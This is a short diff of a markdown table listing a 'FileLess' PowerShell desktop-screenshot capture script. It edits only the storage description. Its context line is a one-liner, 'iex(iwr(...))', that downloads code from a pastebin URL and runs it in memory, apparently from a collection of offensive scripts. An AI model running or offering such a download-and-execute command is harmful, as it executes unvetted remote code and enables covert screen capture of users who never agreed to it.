@@ -43,7 +43,7 @@
 
 |Description|Privileges|Interpreter|Storage|
 |---|---|---|---|
-|Capture desktop screenshot and save to TMP (FileLess)|🚶 UserLand|powershell|Working Dir + $Env:TMP|
+|Capture desktop screenshot and save to TMP (FileLess)|🚶 UserLand|powershell|FileLess + $Env:TMP (screenshots)|
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
